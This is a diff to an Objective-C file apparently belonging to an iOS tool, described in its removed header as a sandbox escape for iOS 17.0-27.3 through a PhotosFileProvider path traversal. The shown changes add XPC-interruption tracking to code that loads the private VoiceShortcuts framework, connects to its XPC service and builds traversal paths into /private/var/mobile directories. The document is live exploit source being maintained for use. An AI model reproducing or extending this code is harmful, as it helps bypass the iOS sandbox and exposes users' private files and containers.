@@ -1,16 +1,3 @@
-//
-//  blob_swap.m
-//  ByeTunes
-//
-//  iOS 17.0-27.3 sandbox escape via PhotosFileProvider path traversal.
-//  Ported from blobswap (https://github.com/rooootdev/blobswap) by roooot.
-//
-//  This program is free software: you can redistribute it and/or modify
-//  it under the terms of the GNU General Public License as published by
-//  the Free Software Foundation, either version 3 of the License, or
-//  (at your option) any later version.
-//
-
 #include <dlfcn.h>
 #include <stdio.h>
 #include <sys/stat.h>
@@ -29,13 +16,19 @@
 static NSXPCConnection *g_conn;
 static id<bs_voice_shortcuts> g_proxy;
 static NSData *g_carrier;
+static BOOL g_interrupted = NO;
 
 void bs_set_carrier(NSData *bookmark) {
     g_carrier = [bookmark copy];
 }
 
+BOOL bs_connection_interrupted(void) {
+    return g_interrupted;
+}
+
 static bool bs_connect(void) {
     if (g_proxy) return true;
+    g_interrupted = NO;
 
     dlopen("/System/Library/PrivateFrameworks/VoiceShortcuts.framework/VoiceShortcuts", RTLD_NOW);
     Protocol *protocol = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
@@ -49,8 +42,8 @@ static bool bs_connect(void) {
     if (!g_conn) return false;
 
     g_conn.remoteObjectInterface = [NSXPCInterface interfaceWithProtocol:protocol];
-    g_conn.invalidationHandler = ^{ printf("(bs) xpc conn invalidated\n"); };
-    g_conn.interruptionHandler = ^{ printf("(bs) xpc conn interrupted\n"); };
+    g_conn.invalidationHandler = ^{ g_interrupted = YES; printf("(bs) xpc conn invalidated\n"); };
+    g_conn.interruptionHandler = ^{ g_interrupted = YES; printf("(bs) xpc conn interrupted\n"); };
 
     [g_conn resume];
     g_proxy = [g_conn remoteObjectProxyWithErrorHandler:^(NSError *e) {
@@ -115,7 +108,6 @@ void bs_grant(const char *target_cstr) {
         return;
     }
 
-    // Build the relative traversal item based on target
     NSString *media = @"/private/var/mobile/Media";
     NSString *containers = @"/private/var/mobile/Containers";
     NSString *relative;
